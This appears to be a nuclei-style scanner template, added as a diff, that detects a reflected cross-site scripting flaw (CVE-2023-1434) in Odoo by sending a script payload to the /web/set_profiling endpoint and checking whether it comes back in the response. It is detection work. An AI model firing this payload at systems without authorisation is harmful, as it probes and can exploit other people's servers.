@@ -1,0 +1,41 @@
+id: odoo-xss
+name: Odoo - Cross-Site Scripting
+author: DhiyaneshDK
+severity: medium
+description: Odoo is a business suite that has features for many business-critical areas, such as e-commerce, billing, or CRM. Versions before the 16.0 release are vulnerable to CVE-2023-1434 and is caused by an incorrect content type being set on an API endpoint.
+tags:
+- odoo
+- xss
+- vkev
+- vuln
+- nuclei
+references:
+- https://www.sonarsource.com/blog/odoo-get-your-content-type-right-or-else
+- https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-1434
+info:
+  cwe-id: CWE-79
+  remediation: 'Apply the latest security patches or updates provided by the vendor to fix this vulnerability.
+
+    '
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /web/set_profiling?profile=0&collectors=<script>alert(document.domain)</script>
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <script>alert(document.domain)</script>
+    - '"params":'
+    - session
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
